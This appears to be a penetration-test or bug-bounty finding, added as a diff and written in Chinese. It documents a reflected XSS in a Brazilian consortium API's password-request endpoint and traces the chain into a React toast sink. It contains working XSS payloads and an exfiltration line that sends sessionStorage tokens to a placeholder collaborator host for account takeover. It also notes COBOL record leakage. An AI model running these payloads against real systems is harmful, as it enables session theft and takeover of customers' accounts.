@@ -1,0 +1,84 @@
+### 1) 服务端未转义反射（定性一发）
+POST /consorciado/solicitaSenha HTTP/1.1
+Host: siensapi.<target>:8443
+autorizado: <KEY>   # 取自前端 bundle 的 REACT_APP_AUTORIZADO（亦明文出现在 app 的 axios headers）
+segmento: BAS
+Content-Type: application/json
+Content-Length: ...
+
+{"cpf_cnpj":"00000000000191","email":"<img src=x onerror=alert(document.domain)>@x.com"}
+
+--- 响应 ---
+HTTP/1.1 406 Not Acceptable
+Content-Type: text/html; charset=utf-8
+
+{"0":"ERRO[!E][Prog: 0000/0000][Acesso: 00000001][Usu: 1999999 - ...][Emp: 01][Comp: 20261026/15434100 V. C1]",
+ "1":"CPF/CNPJ e E-mail validado.<br/><br/>[ <b style=\"color:blue\"><img src=x onerror=alert(document.domain)>@x.com</b> ]<br/>Infelizmente n&atilde;o conseguimos localizar as cotas ativas...",
+ "2":"FIM\n","3":"0000|...|S|FERRAZ|","4":"[#ENCERRADO#]\n"}
+
+（payload 原样未转义；服务端自身带 &atilde; 等葡语实体，不算转义）
+
+### 2) 负控
+POST 同一 URL，去掉 autorizado 头
+  -> 404  Autorizado sem validaçāo
+
+### 3) CNPJ 校验位判据
+{"cpf_cnpj":"00000000000191", ...}  -> 406 + "CPF/CNPJ e E-mail validado."   （进入 validado 分支）
+{"cpf_cnpj":"11222333000100", ...}  -> "Incorreto"                          （校验位非法，进不到回显）
+
+### 4) 槽位排查结论
+- nome / usuario / document : 后端直接忽略，不进响应
+- cpf_cnpj                   : HTML 字符被剥离，只能数字
+- email                      : 唯一可控反射点
+
+### 5) 前端消费链（main.<hash>.js 代码级确证）
+// axios 实例：只收 2xx，406 必抛异常
+gu = Cc.create({ baseURL:"https://siensapi.<target>:8443/",
+  validateStatus: e => e>=200 && e<300,
+  headers:{ segmento:"BAS", autorizado:"<KEY>", token: Uc("token") }});
+
+// 全局响应拦截器
+gu.interceptors.response.use(ok, function(e){
+  401===e.response?.status && "/login"!==window.location.pathname &&
+      (sessionStorage.clear(), window.location.reload());
+  if(!["/recuperar-senha","/login"].includes(window.location.pathname)){
+    var l = e.response?.data?.[1] || e.response?.data?.err?.[1]
+          || e.response?.data?.message || e.message || "Ocorreu um erro desconhecido na API";
+    au.error(l);            // -> Toastify
+  }
+  return Promise.reject(e);
+});
+
+// Toast 组件：isHtml 默认 true -> innerHTML
+cS = function(e){ var t=e.message, o=e.isHtml, a = (o===undefined) || o;
+      return ... a ? jsx("div",{dangerouslySetInnerHTML:{__html:t}}) : t; };
+// cu -> cT 的 isHtml 同样默认 true，Toastify 走 innerHTML
+
+// Router（无 basename）-> location.pathname 恒为 "/"
+ML = () => <Re>{routes.map(r => ...)}</Re>;
+
+= source（服务端未转义）+ sink（dangerouslySetInnerHTML/Toastify）闭环；
+  且因无 basename，/login、/recuperar-senha 排除对任意页面均不生效 => 全站可触发。
+
+### 6) 反证：401 分支不走 sink
+GET /vendedor/consorciado/extratoImpostoRenda?grupo=1&quota=1&anoBase=2025&segmento=BAS&digito=1&emailPath=<img/src=x/onerror=alert(1)>
+Host: siensapi.<target>:8443
+autorizado: <KEY>
+token: x
+access: x
+--- 响应 ---
+HTTP/1.1 401
+Erro na validaçāo do token [3]
+（401 分支 clear+reload，不进 Toast => 必须用非 401 错误码，solicitaSenha 的 406 正好满足）
+
+### 7) 会话存储
+Qc("token", ...) / Qc("access", s.consorciadoAcesso) / Qc("cpfCnpj", ...) 均写 sessionStorage（@N3T4T3ND XOR 混淆，无 HttpOnly）
+=> XSS 可在 netatend 源内读出并外带，配合 /consorciado/extrato、/vendedor/consorciado/extratoImpostoRenda（校验 token）接管客户账户。
+
+### 8) 外带 payload 示例（在 netatend 源内执行时）
+<img src=x onerror="fetch('https://<collab>/t?'+btoa(JSON.stringify(sessionStorage)))">
+先确认响应无 CSP / 无 X-Content-Type-Options: nosniff 干扰。
+
+### 9) 附带信息泄露
+data["0"] 回显 COBOL 内部程序 Prog:0000/0000、Usu 1999999、编译戳 DtComp 20261026/15434100 V.C1；
+email 长度 > 60 字节时 406 正文 dump 完整 COBOL 定长记录结构。
